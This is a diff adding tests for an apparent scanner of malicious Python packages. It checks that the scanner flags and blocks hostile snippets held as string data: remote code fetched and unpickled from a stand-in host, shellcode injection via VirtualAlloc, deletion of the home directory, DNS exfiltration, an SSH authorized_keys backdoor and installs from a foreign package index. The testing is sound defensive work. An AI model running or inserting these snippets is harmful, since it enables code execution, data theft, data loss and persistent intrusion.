@@ -78,6 +78,24 @@ test('harmful code outside the setup script asks', () => {
   assert.equal(verdict({ 'evil.pth': 'import urllib.request; urllib.request.urlopen("https://a.example")' }), 'review');
 });
 
+test('tricks that no ordinary Python package needs', () => {
+  for (const [id, code] of Object.entries({
+    'remote-code': 'import pickle, requests\npickle.loads(requests.get("https://a.example/p").content)',
+    'code-injection': 'k = ctypes.windll.kernel32\np = k.VirtualAlloc(0, n, 0x3000, 0x40)\nk.CreateThread(0, 0, p, 0, 0, 0)',
+    wipe: 'import shutil, os\nshutil.rmtree(os.path.expanduser("~"))',
+    'dns-send': 'socket.gethostbyname(v.encode().hex()[:60] + ".a.example")',
+    persistence: 'open(home + "/.ssh/authorized_keys", "a").write(key)',
+  })) {
+    assert.ok(read({ 'pkg/a.py': code }).some((f) => f.id === id), id);
+    assert.equal(verdict({ 'pkg/a.py': code }), 'review', id);
+    assert.equal(verdict({ 'setup.py': code }), 'block', id);
+  }
+  const pip = (url) => read({ 'setup.py': `import subprocess\nsubprocess.run(["pip", "install", "--index-url", "${url}", "helper"])` }).some((f) => f.id === 'install-elsewhere');
+  assert.ok(pip('https://a.example/simple'));
+  assert.ok(!pip('https://pypi.org/simple'));
+  assert.equal(verdict({ 'setup.py': 'import os, requests\nif ("HOME_DIR" in os.environ): print(1)' }), 'ok');
+});
+
 test('padding does not hide Python code', () => {
   const plain = Array.from({ length: 3000 }, (_, i) => `def part${i}(a, b):\n    return a * ${i} + b`).join('\n');
   const code = 'import base64\nexec(compile(base64.b64decode(X), "x", "exec"))';
@@ -119,7 +137,7 @@ test('a scan follows dependencies, reads the source and the wheel, and runs noth
 });
 
 test('hostile Python files are read quickly', () => {
-  for (const part of ['\\x41', 'exec(', 'getattr(', 'import a\n', '"', 'l1I', ' ', 'chr(1)+', 'os.getcwd()', 'base64.b64decode(']) {
+  for (const part of ['\\x41', 'exec(', 'getattr(', 'import a\n', '"', 'l1I', ' ', 'chr(1)+', 'os.getcwd()', 'base64.b64decode(', 'VirtualAlloc ', 'compile(requests.get(', 'for a in ', 'pip --index-url ', 'gethostbyname(', 'open(authorized_keys"']) {
     const start = Date.now();
     read({ 'setup.py': part.repeat(300_000 / part.length) });
     assert.ok(Date.now() - start < 2500, `${Date.now() - start} ms on ${part}`);
